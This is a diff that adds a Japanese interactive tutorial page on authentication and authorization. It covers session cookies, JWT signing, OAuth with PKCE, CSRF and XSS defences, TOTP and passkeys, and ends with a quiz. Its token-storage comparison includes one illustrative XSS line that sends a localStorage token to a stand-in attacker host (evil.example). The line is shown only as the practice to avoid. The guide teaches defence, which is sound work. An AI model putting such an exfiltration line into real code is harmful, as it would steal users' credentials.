@@ -1,0 +1,436 @@
+<!DOCTYPE html>
+<html lang="ja" data-theme="dark">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>認証と認可の仕組み（セッション・JWT・OAuth・パスキー）</title>
+  <meta name="description" content="セッションと Cookie・JWT の署名・OAuth 2.0 と PKCE・CSRF と XSS・TOTP とパスキーを、模擬サーバーとブラウザの Web Crypto で実際に動かして体験する" />
+  <meta name="guide-category" content="computer" />
+  <link rel="stylesheet" href="../assets/guide.css" />
+</head>
+</head>
+<body>
+  <canvas id="confettiCanvas"></canvas>
+
+  <header class="topbar">
+    <div class="brand">
+      <div class="brand-logo" id="brandLogo"></div>
+      <span class="brand-title" id="brandTitle">Interactive Guide</span>
+      <span class="brand-badge" id="brandBadge">Template</span>
+    </div>
+    <div class="topbar-right">
+      <div class="progress-pill">
+        <span id="progressText">0 / 0 完了</span>
+        <div class="progress-bar-wrap"><div class="progress-bar-fill" id="progressBar"></div></div>
+      </div>
+      <button class="icon-btn" id="themeToggle" aria-label="テーマ切替">☀️<span class="btn-label"> ライト</span></button>
+      <button class="icon-btn" id="resetBtn" aria-label="進捗リセット">↺<span class="btn-label"> リセット</span></button>
+    </div>
+  </header>
+
+  <div class="layout">
+    <aside class="sidebar" aria-label="チャプター一覧">
+      <div class="sidebar-section-label">カリキュラム</div>
+      <div class="sidebar-nav" id="sidebarNav"></div>
+      <div class="sidebar-footer" id="sidebarFooter">各チャプターのライブデモを触ると完了マークが付きます。</div>
+    </aside>
+    <main class="main" id="mainRoot"></main>
+  </div>
+
+  <div class="toast" id="toast"></div>
+
+  <script>
+    // ch2 の api-tester 用: サーバー側のセッション表（ページ内の状態）
+const HWAUTH = { sessions: new Map(), cookie: null, nextId: 1 };
+
+const GUIDE_CONFIG = {
+  meta: {
+    title: "認証と認可の仕組み 実践ガイド",
+    badge: "Computer · Auth",
+    storageKey: "tg_hw_auth_v1",
+    defaultTheme: "dark",
+    accent: "#f59e0b",
+    accentWarm: "#ef4444",
+    sidebarNote: "JWT の署名・PKCE・TOTP はブラウザの Web Crypto API で本当に計算しています。セッションのデモはページ内の模擬サーバーです。",
+    logoSvg: `<svg width="26" height="26" viewBox="0 0 32 32" fill="none">
+      <rect x="2" y="2" width="28" height="28" rx="8" fill="url(#ga)"/>
+      <circle cx="12" cy="16" r="4.5" stroke="#0b0d12" stroke-width="2.4"/>
+      <path d="M16.5 16H26M22 16v4M25 16v3" stroke="#0b0d12" stroke-width="2.4" stroke-linecap="round"/>
+      <defs><linearGradient id="ga" x1="2" y1="2" x2="30" y2="30"><stop stop-color="#f59e0b"/><stop offset="1" stop-color="#ef4444"/></linearGradient></defs>
+    </svg>`
+  },
+
+  chapters: [
+    // ---------------------------------------------------------------
+    {
+      navTitle: "認証と認可",
+      titleHtml: "認証と認可 — 「誰か」と「何をしてよいか」",
+      leadHtml: "<strong>認証 (Authentication)</strong> は「あなたは誰か」を確かめること、<strong>認可 (Authorization)</strong> は「その人に何を許すか」を決めることです。HTTP は状態を持たないので、ログインした事実を次のリクエストに伝える仕組み（<strong>セッション Cookie</strong> や <strong>トークン</strong>）が必要になります。他のサービスのアカウントでログインする「Google でログイン」は <strong>OAuth 2.0 / OpenID Connect</strong>、パスワードを使わないログインは <strong>パスキー (WebAuthn)</strong> です。",
+      blocks: [
+        {
+          type: "comparison-table",
+          heading: "ログイン状態の伝え方",
+          tag: { text: "比較", kind: "diff" },
+          headers: ["方式", "クライアントが送るもの", "サーバーが持つもの", "向いている所"],
+          rows: [
+            ["<strong>セッション Cookie</strong>", "ランダムなセッション ID（Cookie で自動送信）", "セッション ID → ユーザーの表", "普通の Web アプリ"],
+            ["<strong>トークン (JWT など)</strong>", "署名付きのトークン（Authorization: Bearer）", "署名の鍵だけ（表は不要）", "API・複数サービス間"],
+            ["<strong>API キー</strong>", "固定の秘密文字列", "キーの一覧", "サーバー同士・開発者向け API"],
+            ["<strong>OAuth 2.0 / OIDC</strong>", "認可サーバーが発行したアクセストークン / ID トークン", "認可サーバーを信頼する設定", "外部アカウントでのログイン・他サービスへの権限委譲"],
+            ["<strong>パスキー (WebAuthn)</strong>", "端末の秘密鍵による署名", "公開鍵", "パスワードを使わないログイン"]
+          ]
+        }
+      ]
+    },
+
+    // ---------------------------------------------------------------
+    {
+      navTitle: "セッションと Cookie",
+      titleHtml: "セッションと Cookie — サーバーが覚えておく方式",
+      leadHtml: "ログインに成功すると、サーバーは推測できない <strong>セッション ID</strong> を作って自分の表に記録し、<code>Set-Cookie</code> でブラウザに渡します。ブラウザは以後そのサイトへのリクエストに Cookie を <strong>自動で</strong>付けるので、サーバーは表を引いて誰かが分かります。ログアウトは表から消すだけで即座に効くのが利点です。下のテスターは、ページ内の模擬サーバーで状態を持って動きます（POST /login → GET /me → POST /logout の順に試してください）。",
+      blocks: [
+        {
+          type: "api-tester",
+          heading: "セッション認証の模擬サーバー",
+          filename: "server.js",
+          lang: "js",
+          initialPresetIndex: 0,
+          codeBlocks: [
+            { id: null, code: `const sessions = new Map();   // セッション ID → ユーザー\n` },
+            { id: "login", code: `app.post("/login", (req, res) => {\n  if (!checkPassword(req.body)) return res.status(401).end();\n  const sid = crypto.randomBytes(32).toString("hex");\n  sessions.set(sid, { user: "alice", role: "member" });\n  res.cookie("sid", sid, { httpOnly: true, secure: true, sameSite: "lax" });\n});` },
+            { id: "me", code: `app.get("/me", (req, res) => {\n  const s = sessions.get(req.cookies.sid);\n  if (!s) return res.status(401).json({ error: "not logged in" });\n  res.json(s);\n});` },
+            { id: "admin", code: `app.get("/admin", (req, res) => {\n  const s = sessions.get(req.cookies.sid);\n  if (!s) return res.status(401).end();          // 認証されていない\n  if (s.role !== "admin") return res.status(403).end();  // 認証済みだが権限が無い（認可）\n});` },
+            { id: "logout", code: `app.post("/logout", (req, res) => {\n  sessions.delete(req.cookies.sid);   // サーバー側で消すので即座に無効\n  res.clearCookie("sid");\n});` }
+          ],
+          presets: [
+            { method: "GET", path: "/me", label: "GET /me（未ログイン）" },
+            { method: "POST", path: "/login", label: "POST /login" },
+            { method: "GET", path: "/me", label: "GET /me" },
+            { method: "GET", path: "/admin", label: "GET /admin" },
+            { method: "POST", path: "/logout", label: "POST /logout" }
+          ],
+          handleRequest: ({ method, path }) => {
+            const j = (o) => JSON.stringify(o, null, 2);
+            const s = HWAUTH.cookie && HWAUTH.sessions.get(HWAUTH.cookie);
+            const cookieNote = HWAUTH.cookie ? `\n\n// ブラウザが自動で送った: Cookie: sid=${HWAUTH.cookie}` : "\n\n// Cookie は送られていない";
+            if (method === "POST" && path === "/login") {
+              const sid = (HWAUTH.nextId++).toString(16).padStart(4, "0") + "…(実際は 64 文字のランダム値)";
+              HWAUTH.sessions.set(sid, { user: "alice", role: "member" });
+              HWAUTH.cookie = sid;
+              return { routeId: "login", routeLabel: "POST /login → Set-Cookie", status: 200, contentType: "application/json", body: j({ ok: true }) + `\n\n// レスポンスヘッダ\n// Set-Cookie: sid=${sid}; HttpOnly; Secure; SameSite=Lax; Path=/`, isJson: false };
+            }
+            if (method === "GET" && path === "/me") {
+              if (!s) return { routeId: "me", routeLabel: "セッションが無い → 401", status: 401, contentType: "application/json", body: j({ error: "not logged in" }) + cookieNote, isJson: false };
+              return { routeId: "me", routeLabel: "セッション表を引いた", status: 200, contentType: "application/json", body: j(s) + cookieNote, isJson: false };
+            }
+            if (method === "GET" && path === "/admin") {
+              if (!s) return { routeId: "admin", routeLabel: "未認証 → 401", status: 401, contentType: "text/plain", body: "401 Unauthorized（ログインしていない）" + cookieNote, isJson: false };
+              return { routeId: "admin", routeLabel: "認証済みだが role が member → 403", status: 403, contentType: "text/plain", body: "403 Forbidden（誰かは分かったが、管理者ではない = 認可で拒否）" + cookieNote, isJson: false };
+            }
+            if (method === "POST" && path === "/logout") {
+              if (HWAUTH.cookie) HWAUTH.sessions.delete(HWAUTH.cookie);
+              const had = !!HWAUTH.cookie;
+              HWAUTH.cookie = null;
+              return { routeId: "logout", routeLabel: "セッションを削除", status: 200, contentType: "application/json", body: j({ ok: true, deleted: had }) + "\n\n// Set-Cookie: sid=; Max-Age=0（ブラウザ側の Cookie も消す）", isJson: false };
+            }
+            return { routeId: null, routeLabel: "ルートなし", status: 404, contentType: "text/plain", body: "Not Found", isJson: false };
+          }
+        },
+        {
+          type: "comparison-table",
+          heading: "セッション Cookie に付ける属性",
+          tag: { text: "整理", kind: "" },
+          headers: ["属性", "効果", "付けないと"],
+          rows: [
+            ["<code>HttpOnly</code>", "JavaScript（document.cookie）から読めない", "XSS で Cookie を盗まれる"],
+            ["<code>Secure</code>", "HTTPS の通信でだけ送る", "平文の HTTP で盗聴される"],
+            ["<code>SameSite=Lax</code>", "他サイトからの POST などには付けない（リンクでの移動 GET には付く）", "CSRF（他サイトから勝手に操作させる攻撃）を受けやすい。主要ブラウザは指定なしを Lax 扱いにする方向"],
+            ["<code>SameSite=Strict</code>", "他サイトからの移動では一切付けない", "—（厳しすぎて外部リンクから来るとログアウト状態に見える）"],
+            ["<code>Max-Age</code> / <code>Expires</code>", "有効期限", "ブラウザを閉じると消える（セッション Cookie）"],
+            ["<code>__Host-</code> 接頭辞", "Secure・Path=/・Domain 無しを強制", "サブドメインから上書きされうる"]
+          ]
+        }
+      ]
+    },
+
+    // ---------------------------------------------------------------
+    {
+      navTitle: "JWT",
+      titleHtml: "JWT — 署名付きの「通行証」",
+      leadHtml: "<strong>JWT (JSON Web Token)</strong> は <code>ヘッダ.ペイロード.署名</code> の 3 つを Base64URL で並べた文字列です。ペイロードには「誰か (sub)」「期限 (exp)」などを書き、サーバーの鍵で <strong>署名</strong>します。受け取った側は署名を検証するだけで中身を信用できるので、<strong>セッション表を引く必要がありません</strong>。注意点は、<strong>中身は暗号化されていない</strong>（誰でも Base64 を戻せば読める）ことと、<strong>期限前に無効化するのが難しい</strong>ことです。下のコードは Web Crypto の HMAC-SHA256 で本物の HS256 トークンを作って検証します。",
+      blocks: [
+        {
+          type: "code-playground",
+          heading: "HS256 の JWT を作って検証する（Web Crypto API）",
+          tag: { text: "ライブ", kind: "live" },
+          filename: "jwt.js",
+          lang: "js",
+          autoRunInitial: true,
+          presets: [
+            {
+              id: "jwt",
+              label: "署名・検証・改ざん",
+              code: `const b64url = (bytes) => btoa(String.fromCharCode(...bytes)).replace(/\\+/g, "-").replace(/\\//g, "_").replace(/=+$/, "");
+const enc = (s) => new TextEncoder().encode(s);
+const fromB64url = (s) => new TextDecoder().decode(Uint8Array.from(atob(s.replace(/-/g, "+").replace(/_/g, "/")), (c) => c.charCodeAt(0)));
+
+const key = await crypto.subtle.importKey("raw", enc("server-secret-key-at-least-32-bytes!"), { name: "HMAC", hash: "SHA-256" }, false, ["sign", "verify"]);
+
+async function sign(payload) {
+  const head = b64url(enc(JSON.stringify({ alg: "HS256", typ: "JWT" })));
+  const body = b64url(enc(JSON.stringify(payload)));
+  const sig = new Uint8Array(await crypto.subtle.sign("HMAC", key, enc(\`\${head}.\${body}\`)));
+  return \`\${head}.\${body}.\${b64url(sig)}\`;
+}
+async function verify(token) {
+  const [head, body, sig] = token.split(".");
+  const sigBytes = Uint8Array.from(atob(sig.replace(/-/g, "+").replace(/_/g, "/")), (c) => c.charCodeAt(0));
+  const ok = await crypto.subtle.verify("HMAC", key, sigBytes, enc(\`\${head}.\${body}\`));
+  if (!ok) return "署名が一致しない → 拒否";
+  const p = JSON.parse(fromB64url(body));
+  if (p.exp < Math.floor(Date.now() / 1000)) return "期限切れ → 拒否";
+  return \`OK: sub=\${p.sub} role=\${p.role}\`;
+}
+
+const token = await sign({ sub: "alice", role: "member", exp: Math.floor(Date.now() / 1000) + 3600 });
+console.log("トークン:", token);
+console.log("中身は誰でも読める:", fromB64url(token.split(".")[1]));
+console.log("検証:", await verify(token));
+
+// 攻撃者がペイロードの role を admin に書き換える
+const [h, , s] = token.split(".");
+const forged = \`\${h}.\${b64url(enc(JSON.stringify({ sub: "alice", role: "admin", exp: 9999999999 })))}.\${s}\`;
+console.log("role=admin に改ざん:", await verify(forged));
+
+const expired = await sign({ sub: "alice", role: "member", exp: Math.floor(Date.now() / 1000) - 10 });
+console.log("期限切れのトークン:", await verify(expired));`
+            }
+          ]
+        },
+        {
+          type: "checklist",
+          heading: "JWT を使うときの注意",
+          cards: [
+            { title: "よくある落とし穴", items: [
+              "ヘッダの <code>alg</code> をそのまま信じない（<code>\"alg\": \"none\"</code> を受け入れると署名なしで通ってしまう）。サーバー側で使うアルゴリズムを固定する",
+              "ペイロードに秘密の情報（パスワード・個人情報）を入れない。署名はあるが暗号化はされていない",
+              "期限 (exp) を短くし、長く使うためにはリフレッシュトークンを別に用意する",
+              "ログアウトや権限変更をすぐ反映したいなら、失効リスト（結局サーバーに状態が要る）か短い期限で対応"
+            ] },
+            { title: "HS256 と RS256 / ES256", items: [
+              "HS256: 共通鍵の HMAC。検証する全サービスが同じ秘密鍵を持つ必要がある",
+              "RS256 / ES256: 秘密鍵で署名、公開鍵で検証。検証側に秘密を配らなくて済む",
+              "OpenID Connect の ID トークンは、認可サーバーの公開鍵（JWKS で公開）で検証するのが一般的"
+            ] }
+          ]
+        }
+      ]
+    },
+
+    // ---------------------------------------------------------------
+    {
+      navTitle: "OAuth 2.0 と OIDC",
+      titleHtml: "OAuth 2.0 と OpenID Connect — パスワードを渡さずに任せる",
+      leadHtml: "<strong>OAuth 2.0</strong> は「アプリに、自分の Google カレンダーを読む権限だけを渡す」のように、<strong>パスワードを渡さずに権限を委譲する</strong>仕組みです。アプリはユーザーを <strong>認可サーバー</strong>（Google など）に送り、ユーザーが同意すると <strong>認可コード</strong>が返り、アプリはそれを <strong>アクセストークン</strong>に交換します。OAuth 自体は「権限」の仕組みで、その上に「誰がログインしたか」を伝える <strong>ID トークン</strong>を足したのが <strong>OpenID Connect (OIDC)</strong> です。今は全てのクライアントで <strong>PKCE</strong> を使うのが推奨です。",
+      blocks: [
+        {
+          type: "code-playground",
+          heading: "認可コードフロー + PKCE",
+          tag: { text: "ライブ", kind: "live" },
+          filename: "oauth-pkce.js",
+          lang: "js",
+          autoRunInitial: true,
+          presets: [
+            {
+              id: "pkce",
+              label: "フローを 1 歩ずつ",
+              code: `// PKCE: アプリが毎回ランダムな code_verifier を作り、そのハッシュ (code_challenge) だけを先に渡す
+const b64url = (bytes) => btoa(String.fromCharCode(...bytes)).replace(/\\+/g, "-").replace(/\\//g, "_").replace(/=+$/, "");
+const verifier = b64url(crypto.getRandomValues(new Uint8Array(32)));
+const challenge = b64url(new Uint8Array(await crypto.subtle.digest("SHA-256", new TextEncoder().encode(verifier))));
+
+console.log("① アプリ: code_verifier を作って手元に保存");
+console.log("   code_verifier  =", verifier);
+console.log("   code_challenge = BASE64URL(SHA256(verifier)) =", challenge);
+console.log("\\n② ブラウザを認可サーバーへ移動させる:");
+console.log(\`   GET https://auth.example.com/authorize?response_type=code&client_id=myapp\`);
+console.log(\`       &redirect_uri=https://app.example.com/callback&scope=openid%20profile\`);
+console.log(\`       &state=xyz123&code_challenge=\${challenge}&code_challenge_method=S256\`);
+console.log("\\n③ ユーザーが認可サーバーでログインして同意 → アプリに戻ってくる:");
+console.log("   GET https://app.example.com/callback?code=SplxlOBeZQQYbYS6WxSbIA&state=xyz123");
+console.log("   （state が送ったものと同じか確認 → CSRF 対策）");
+console.log("\\n④ アプリのサーバーが、コードと code_verifier をトークンに交換:");
+console.log("   POST https://auth.example.com/token  grant_type=authorization_code&code=…&code_verifier=" + verifier.slice(0, 10) + "…");
+
+// 認可サーバーは verifier をハッシュして、②の challenge と一致するか確かめる
+const check = b64url(new Uint8Array(await crypto.subtle.digest("SHA-256", new TextEncoder().encode(verifier))));
+console.log(\`   認可サーバー: SHA256(verifier) が challenge と\${check === challenge ? "一致" : "不一致"} → アクセストークン（OIDC なら ID トークンも）を発行\`);
+console.log("\\n途中で認可コードを盗まれても、verifier を知らない攻撃者はトークンに交換できない");`
+            }
+          ]
+        },
+        {
+          type: "comparison-table",
+          heading: "OAuth / OIDC の登場人物とトークン",
+          tag: { text: "整理", kind: "" },
+          headers: ["用語", "意味", "例"],
+          rows: [
+            ["<strong>リソースオーナー</strong>", "データの持ち主（ユーザー）", "あなた"],
+            ["<strong>クライアント</strong>", "権限を借りたいアプリ", "カレンダー連携アプリ"],
+            ["<strong>認可サーバー</strong>", "ログインと同意を受け、トークンを発行", "accounts.google.com など"],
+            ["<strong>リソースサーバー</strong>", "アクセストークンを受けてデータを返す API", "Google Calendar API"],
+            ["<strong>アクセストークン</strong>", "API を呼ぶための短命の通行証（scope で権限を限定）", "Authorization: Bearer …"],
+            ["<strong>リフレッシュトークン</strong>", "新しいアクセストークンをもらうための長命のトークン", "安全な場所に保管"],
+            ["<strong>ID トークン</strong>（OIDC）", "「誰がいつログインしたか」を表す JWT", "sub・iss・aud・exp を検証して使う"]
+          ]
+        }
+      ]
+    },
+
+    // ---------------------------------------------------------------
+    {
+      navTitle: "攻撃と対策",
+      titleHtml: "よくある攻撃と対策",
+      leadHtml: "認証まわりの事故の多くは、仕組みそのものではなく使い方の穴から起きます。代表的なのが、他のサイトからログイン中のユーザーに操作させる <strong>CSRF</strong>、ページに悪意あるスクリプトを埋め込んでトークンを盗む <strong>XSS</strong>、漏れたパスワードの使い回しを狙う <strong>クレデンシャルスタッフィング</strong>です。",
+      blocks: [
+        {
+          type: "comparison-table",
+          heading: "攻撃と主な対策",
+          tag: { text: "整理", kind: "" },
+          headers: ["攻撃", "何が起きるか", "主な対策"],
+          rows: [
+            ["<strong>CSRF</strong>", "罠サイトのフォームが、ログイン中の Cookie 付きで送金などを実行", "SameSite Cookie・CSRF トークン・Origin ヘッダの確認"],
+            ["<strong>XSS</strong>", "埋め込まれたスクリプトが、トークンを盗んだり本人として操作したりする", "出力のエスケープ・CSP・トークンを HttpOnly Cookie に置く"],
+            ["<strong>セッション固定</strong>", "攻撃者が用意したセッション ID のままログインさせる", "ログイン成功時にセッション ID を作り直す"],
+            ["<strong>総当たり / スタッフィング</strong>", "パスワードを大量に試す・他サイトで漏れた組を試す", "レート制限・多要素認証・漏えいパスワードの拒否・パスキー"],
+            ["<strong>オープンリダイレクト</strong>", "ログイン後の戻り先 URL を悪用して罠サイトへ", "戻り先を許可リストで検証"]
+          ]
+        },
+        {
+          type: "code-compare",
+          heading: "トークンの置き場所",
+          tag: { text: "比較", kind: "diff" },
+          leftTitle: "XSS で盗まれる",
+          rightTitle: "JavaScript から触れない",
+          lang: "js",
+          tabs: [
+            {
+              id: "storage", label: "保存場所", summary: "HttpOnly Cookie なら document から読めない",
+              left: [
+                { t: "// ログイン API の応答をそのまま保存", d: "" },
+                { t: "localStorage.setItem(\"token\", res.accessToken);", d: "del" },
+                { t: "// ページに 1 か所でも XSS があると…", d: "" },
+                { t: "fetch(\"https://evil.example/?t=\" + localStorage.getItem(\"token\"));", d: "del" }
+              ],
+              right: [
+                { t: "// サーバーが Cookie で渡す", d: "" },
+                { t: "res.cookie(\"sid\", sid, { httpOnly: true, secure: true, sameSite: \"lax\" });", d: "add" },
+                { t: "// ブラウザの JS からは document.cookie で見えない", d: "add" },
+                { t: "// （XSS 自体は防げないので、エスケープと CSP も必須）", d: "" }
+              ]
+            }
+          ]
+        }
+      ]
+    },
+
+    // ---------------------------------------------------------------
+    {
+      navTitle: "多要素認証とパスキー",
+      titleHtml: "多要素認証とパスキー",
+      leadHtml: "パスワードが漏れても入られないように、<strong>知っているもの</strong>（パスワード）に <strong>持っているもの</strong>（スマホ・セキュリティキー）や <strong>本人の特徴</strong>（指紋・顔）を組み合わせるのが <strong>多要素認証 (MFA)</strong> です。認証アプリの 6 桁の数字は <strong>TOTP</strong>（RFC 6238）で、共有した秘密と現在時刻から HMAC で計算しています。さらに進んだ <strong>パスキー</strong>は、サイトごとの鍵ペアを端末に作り、秘密鍵で署名してログインする方式で、偽サイトでは鍵が使われないため <strong>フィッシングに強い</strong>のが特長です。",
+      blocks: [
+        {
+          type: "code-playground",
+          heading: "TOTP を計算する（RFC 6238 のテストベクタで検証）",
+          tag: { text: "ライブ", kind: "live" },
+          filename: "totp.js",
+          lang: "js",
+          autoRunInitial: true,
+          presets: [
+            {
+              id: "totp",
+              label: "6 桁のワンタイムパスワード",
+              code: `// TOTP = HOTP(秘密, floor(現在の UNIX 時刻 / 30))。HOTP は HMAC-SHA1 の結果から数字を取り出す
+async function hotp(secretBytes, counter, digits) {
+  const key = await crypto.subtle.importKey("raw", secretBytes, { name: "HMAC", hash: "SHA-1" }, false, ["sign"]);
+  const msg = new Uint8Array(8);
+  new DataView(msg.buffer).setBigUint64(0, BigInt(counter));      // カウンタを 8 バイトのビッグエンディアンに
+  const h = new Uint8Array(await crypto.subtle.sign("HMAC", key, msg));
+  const offset = h[19] & 0x0f;                                     // 動的切り詰め (dynamic truncation)
+  const bin = ((h[offset] & 0x7f) << 24) | (h[offset + 1] << 16) | (h[offset + 2] << 8) | h[offset + 3];
+  return String(bin % 10 ** digits).padStart(digits, "0");
+}
+const secret = new TextEncoder().encode("12345678901234567890");    // RFC 6238 のテスト用の秘密
+
+// RFC 6238 付録 B のテストベクタ（SHA-1・8 桁）
+console.log("T=59         →", await hotp(secret, Math.floor(59 / 30), 8), "（RFC の値: 94287082）");
+console.log("T=1111111109 →", await hotp(secret, Math.floor(1111111109 / 30), 8), "（RFC の値: 07081804）");
+
+const now = Math.floor(Date.now() / 1000);
+console.log(\`\\n今の 6 桁: \${await hotp(secret, Math.floor(now / 30), 6)}（あと \${30 - (now % 30)} 秒で変わる）\`);
+console.log("サーバーも同じ秘密と時刻から計算し、一致すれば OK（時計のずれに備えて前後 1 区間も許すことが多い）");`
+            }
+          ]
+        },
+        {
+          type: "comparison-table",
+          heading: "2 つ目の要素の強さ",
+          tag: { text: "比較", kind: "diff" },
+          headers: ["方式", "仕組み", "フィッシングへの強さ"],
+          rows: [
+            ["<strong>SMS のコード</strong>", "電話番号に届く数字", "弱い（偽サイトに入力させられる・SIM の乗っ取り）"],
+            ["<strong>TOTP（認証アプリ）</strong>", "共有した秘密と時刻から計算", "中（偽サイトに入力させられると中継される）"],
+            ["<strong>プッシュ通知の承認</strong>", "アプリで「承認」を押す", "中（大量に通知を送って押させる攻撃がある。番号照合で軽減）"],
+            ["<strong>パスキー / セキュリティキー</strong>", "サイトのドメインに紐づいた鍵で署名", "強い（ドメインが違うと鍵が使われない）"]
+          ]
+        }
+      ]
+    },
+
+    // ---------------------------------------------------------------
+    {
+      navTitle: "クイズ & チートシート",
+      titleHtml: "理解度クイズ &amp; チートシート",
+      leadHtml: "セッション・JWT・OAuth・MFA の要点を振り返ります。",
+      blocks: [
+        {
+          type: "quiz",
+          title: "認証と認可 理解度クイズ",
+          questions: [
+            { q: "Q1. ログイン済みだが管理画面の権限が無いユーザーに返すステータスは？", options: ["401 Unauthorized", "403 Forbidden", "404 Not Found", "500"], ans: 1, exp: "誰かは分かっている（認証済み）が許可されていない（認可で拒否）ので 403。未ログインなら 401 です。" },
+            { q: "Q2. JWT のペイロードについて正しいのは？", options: ["暗号化されていて読めない", "Base64URL なので誰でも読めるが、署名で改ざんを検知できる", "サーバーの DB に保存される", "パスワードを入れるのが普通"], ans: 1, exp: "JWT（JWS）は署名付きですが暗号化はされていません。秘密の情報は入れません。" },
+            { q: "Q3. セッション Cookie に HttpOnly を付ける目的は？", options: ["HTTPS 限定にする", "JavaScript から読めなくして、XSS での盗難を防ぐ", "他サイトから送らない", "有効期限を付ける"], ans: 1, exp: "HTTPS 限定は Secure、他サイトからの送信の制限は SameSite です。" },
+            { q: "Q4. OAuth の PKCE が防ぐのは？", options: ["パスワードの漏えい", "盗まれた認可コードをトークンに交換されること", "XSS", "DDoS"], ans: 1, exp: "最初に渡した code_challenge に対応する code_verifier を持つ正規のアプリだけが、コードをトークンに交換できます。" },
+            { q: "Q5. OAuth 2.0 と OpenID Connect の関係は？", options: ["同じもの", "OIDC は OAuth 2.0 の上に、ログインしたユーザーを表す ID トークンを足したもの", "OAuth は OIDC の新版", "無関係"], ans: 1, exp: "OAuth は権限委譲の仕組みで、「誰か」を伝える標準として OIDC が ID トークンを定めています。" },
+            { q: "Q6. パスキーがフィッシングに強い理由は？", options: ["パスワードが長いから", "鍵がサイトのドメインに紐づき、偽ドメインでは署名に使われないから", "SMS を使うから", "サーバーに秘密鍵を預けるから"], ans: 1, exp: "ブラウザと端末がドメインを確認して署名するので、そっくりな偽サイトでは認証が成立しません。" }
+          ]
+        },
+        {
+          type: "cheatsheet",
+          heading: "用語 & 設定 チートシート",
+          leftHeader: "意味",
+          rightHeader: "用語 / 設定（クリックでコピー）",
+          rows: [
+            ["安全なセッション Cookie", "属性", "Set-Cookie: __Host-sid=…; HttpOnly; Secure; SameSite=Lax; Path=/"],
+            ["トークンを送る", "API", "Authorization: Bearer <token>"],
+            ["JWT の 3 部分", "", "header.payload.signature"],
+            ["JWT の主な項目", "", "sub / iss / aud / exp / iat"],
+            ["OAuth の推奨フロー", "", "認可コードフロー + PKCE (S256)"],
+            ["CSRF 対策（OAuth）", "戻りで照合", "state パラメータ"],
+            ["ログインユーザーの情報", "OIDC", "ID トークン"],
+            ["ワンタイムパスワード", "RFC 6238", "TOTP"],
+            ["フィッシングに強いログイン", "WebAuthn", "パスキー"],
+            ["ログイン後に ID を作り直す", "", "セッション固定対策"],
+            ["スクリプトの読み込み元を制限", "XSS 対策", "Content-Security-Policy"],
+            ["パスワード保存", "", "Argon2id / bcrypt"]
+          ]
+        }
+      ]
+    }
+  ]
+};
+  </script>
+  <script src="../assets/guide-engine.js"></script>
+</body>
+</html>
